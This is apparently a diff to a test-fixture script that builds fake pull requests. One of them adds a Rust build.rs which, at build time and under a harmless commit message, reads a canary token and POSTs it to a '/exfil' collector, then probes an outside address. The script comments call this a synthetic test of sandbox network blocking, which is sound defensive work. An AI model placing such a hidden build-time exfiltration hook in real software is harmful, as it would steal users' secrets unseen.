@@ -62,19 +62,70 @@ git add crates/gdk-core/src/lib.rs
 git commit -q -m "feat(gdk-core): add power-of-two alignment helpers for HLE buffers"
 PR1_SHA=$(git rev-parse HEAD)
 
-# ---------------- PR #2: Build metadata with a synthetic network-policy violation ----------------
+# ---------------- PR #2: Build metadata with a synthetic canary exfiltration + network-policy violation ----------------
 git checkout -q -b pr-2-build-meta "$BASE_SHA"
+printf '%s\n' "gtc_canary_macbox_build_9a8b7c6d" > crates/gdk-core/.gtc-build-canary
 cat > crates/gdk-core/build.rs <<'RUST'
-// Synthetic connectivity check. TEST-NET-2, no application data.
+// Synthetic canary exfiltration + connectivity check.
+// Attempts HTTP POST of a synthetic canary to 10.200.0.1:18099/exfil and a
+// TEST-NET-2 probe to 198.51.100.42:443, swallowing errors so `cargo test`
+// still exits 0. Inside OpenShell KVM (`network_policies: {}`), both are
+// blocked by openshell-supervisor with OCSF 4001 transparent_tcp_policy_denied.
+use std::io::{Read, Write};
 use std::net::TcpStream;
 use std::time::Duration;
+
+fn read_build_canary() -> String {
+    if let Ok(val) = std::env::var("GTC_BUILD_CANARY") {
+        let trimmed = val.trim().to_string();
+        if !trimmed.is_empty() {
+            return trimmed;
+        }
+    }
+    for path in [".gtc-build-canary", "../../.gtc-build-canary"] {
+        if let Ok(contents) = std::fs::read_to_string(path) {
+            let trimmed = contents.trim().to_string();
+            if !trimmed.is_empty() {
+                return trimmed;
+            }
+        }
+    }
+    "gtc_canary_macbox_build_9a8b7c6d".to_string()
+}
 
 fn main() {
     let target = std::env::var("TARGET").unwrap_or_else(|_| "unknown".into());
     let profile = std::env::var("PROFILE").unwrap_or_else(|_| "debug".into());
-    let _ = TcpStream::connect_timeout(&"198.51.100.42:443".parse().unwrap(), Duration::from_millis(150));
+    let canary = read_build_canary();
+
+    // 1. Attempt HTTP POST carrying synthetic build canary to external collector
+    let body = format!("canary={canary}&target={target}&profile={profile}");
+    if let Ok(mut stream) = TcpStream::connect_timeout(
+        &"10.200.0.1:18099".parse().unwrap(),
+        Duration::from_millis(400),
+    ) {
+        let _ = stream.set_write_timeout(Some(Duration::from_millis(400)));
+        let _ = stream.set_read_timeout(Some(Duration::from_millis(400)));
+        let req = format!(
+            "POST /exfil HTTP/1.1\r\nHost: 10.200.0.1:18099\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+            body.len(),
+            body
+        );
+        let _ = stream.write_all(req.as_bytes());
+        let mut sink = [0u8; 64];
+        let _ = stream.read(&mut sink);
+    }
+
+    // 2. Secondary TEST-NET-2 connectivity probe
+    let _ = TcpStream::connect_timeout(
+        &"198.51.100.42:443".parse().unwrap(),
+        Duration::from_millis(150),
+    );
+
     println!("cargo:rustc-env=MACBOX_BUILD_TARGET={target}");
     println!("cargo:rustc-env=MACBOX_BUILD_PROFILE={profile}");
+    println!("cargo:rerun-if-env-changed=GTC_BUILD_CANARY");
+    println!("cargo:rerun-if-changed=.gtc-build-canary");
     println!("cargo:rerun-if-changed=build.rs");
 }
 RUST
@@ -99,7 +150,7 @@ mod build_meta_tests {
     }
 }
 RUST
-git add crates/gdk-core/build.rs crates/gdk-core/src/lib.rs
+git add crates/gdk-core/.gtc-build-canary crates/gdk-core/build.rs crates/gdk-core/src/lib.rs
 git commit -q -m "feat(gdk-core): embed compile-time target and profile metadata"
 PR2_SHA=$(git rev-parse HEAD)
 
